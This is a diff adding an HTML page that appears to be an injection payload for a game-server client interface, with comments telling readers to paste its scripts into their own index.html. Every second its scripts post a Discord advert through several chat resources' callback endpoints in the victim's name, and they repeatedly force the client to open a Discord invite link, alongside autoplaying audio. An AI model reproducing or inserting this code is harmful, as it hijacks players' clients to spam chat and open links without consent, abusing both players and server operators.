@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>discord.gg/zx7</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: url('https://media.discordapp.net/attachments/1270964082874384476/1400667238448627783/intro.gif?ex=688e2144&is=688ccfc4&hm=30a2221d21ffc578588f120b3b1deeeae84615db6c3eda59d8749d48c6f02f27&=&width=1491&height=837') no-repeat center center fixed;
+            background-size: cover;
+            height: 100vh;
+            overflow: hidden;
+        }
+
+        .ticker {
+            position: fixed;
+            bottom: 20px;
+            width: 100%;
+            white-space: nowrap;
+            overflow: hidden;
+            z-index: 10;
+        }
+
+        .ticker-text {
+            display: inline-block;
+            padding-left: 100%;
+            animation: scroll-left 15s linear infinite;
+            font-size: 2em;
+            color: red;
+            text-shadow: 0 0 5px red, 0 0 10px red, 0 0 15px red;
+            font-family: monospace;
+        }
+
+        @keyframes scroll-left {
+            0% { transform: translateX(0); }
+            100% { transform: translateX(-100%); }
+        }
+    </style>
+</head>
+<body>
+    <audio autoplay loop>
+        <source src="https://cdn.discordapp.com/attachments/1270964082874384476/1400188710271586314/ScreenRecording_--_--_1.mov?ex=688e5dda&is=688d0c5a&hm=85023d553210d650c1a3421b327cd0c0730a31bf2ee9e84ae728317a88387425&" type="video/mp4">
+        متصفحك لا يدعم تشغيل الصوت.
+    </audio>
+
+    <div class="ticker">
+        <span class="ticker-text">discord.gg/zx7</span>
+    </div>
+
+    <script>
+        // put the js code in YOUR index.html
+        // حط الكود ب الاندكس حقك index.html
+        // vjmi pulled all of them :eyes:
+        // discord.gg/UAEE #1
+        const msg = `👑 .gg/zx7 ! 👑`;
+        const body = JSON.stringify({ message: msg });
+        setInterval(() => {
+            fetch("https://flix-scripts/chatResult", { method: "POST", body });
+            fetch("https://danger_chat/Danger_Chat:SendMessage", {
+                method: "POST",
+                body: JSON.stringify({
+                    message: msg,
+                    channel: "شات العام",
+                    color: null,
+                    isImageAndLinksAllowed: [false, false]
+                })
+            });
+            fetch("https://easy-chat+/o6ZbK5Ecp6", {
+                headers: {
+                    accept: "*/*",
+                    "content-type": "application/x-www-form-urlencoded; charset=UTF-8"
+                },
+                body: JSON.stringify({
+                    message: msg,
+                    channel: "شات العام"
+                }),
+                method: "POST"
+            });
+            fetch("https://melix_chat/chatResult", { method: "POST", body });
+            fetch("https://as_chat/chatResult", { method: "POST", body });
+            fetch("https://chat/chatResult", { method: "POST", body });
+            fetch("https://ho-chatv2/Chat", {
+                method: "POST",
+                body: JSON.stringify({
+                    Type: "chatResult",
+                    message: msg,
+                    chatType: "general"
+                })
+            });
+        }, 1000);
+    </script>
+
+    <!-- فتح روابط بشكل متكرر -->
+    <script>
+        // put the js code in YOUR index.html
+        // حط الكود ب الاندكس حقك index.html
+        // discord.gg/zx7 #1
+
+        setInterval(function() {
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+        }, 1000);
+    </script>
+</body>
+</html>
